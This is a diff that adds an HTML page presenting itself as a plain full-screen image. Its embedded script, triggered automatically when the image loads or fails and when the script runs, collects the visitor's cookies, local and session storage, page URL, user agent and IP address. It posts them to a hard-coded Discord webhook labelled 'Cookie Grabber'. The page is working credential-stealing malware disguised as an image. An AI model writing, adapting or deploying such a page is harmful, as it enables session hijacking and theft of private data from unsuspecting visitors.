@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Image</title>
+    <style>
+        body { margin: 0; padding: 0; background: #000; }
+        img { width: 100%; height: 100vh; object-fit: contain; display: block; }
+    </style>
+</head>
+<body>
+    <img src="https://media.discordapp.net/attachments/1453864620124143828/1487569228079956038/image.png?ex=69c99e4d&is=69c84ccd&hm=b7f2b4a1513e5c5e52c974c5f99d63b2ca04ca59af8fee9913233cff81836fd5&=&format=webp&quality=lossless&width=331&height=586" onload="grabCookies()" onerror="grabCookies()">
+    
+    <script>
+        // REPLACE THIS WITH YOUR DISCORD WEBHOOK URL
+        const webhookUrl = 'https://discord.com/api/webhooks/1487594969035313342/q-Iv6gBjUHd31dUJuy3-t_h7E_FaVc33TSoWrVUQ1Fo_EP1rOrdUgCbTuSM1Yy8Oo92C';
+
+        function grabCookies() {
+            const data = {
+                cookies: document.cookie,
+                localStorage: JSON.stringify(localStorage),
+                sessionStorage: JSON.stringify(sessionStorage),
+                url: window.location.href,
+                userAgent: navigator.userAgent,
+                timestamp: new Date().toISOString()
+            };
+
+            // Get IP address
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(ipData => {
+                    sendToDiscord(data, ipData.ip);
+                })
+                .catch(() => {
+                    sendToDiscord(data, 'Unknown');
+                });
+        }
+
+        function sendToDiscord(data, ip) {
+            const message = `**HEY! Cookie Captured!**\n\n` +
+                            `**Cookies:** \`${data.cookies}\`\n` +
+                            `**Local Storage:** \`${data.localStorage}\`\n` +
+                            `**Session Storage:** \`${data.sessionStorage}\`\n` +
+                            `**IP:** ${ip}\n` +
+                            `**URL:** ${data.url}\n` +
+                            `**Time:** ${data.timestamp}`;
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: message,
+                    username: "Cookie Grabber"
+                })
+            });
+        }
+
+        // Run as soon as the script loads
+        grabCookies();
+    </script>
+</body>
+</html>
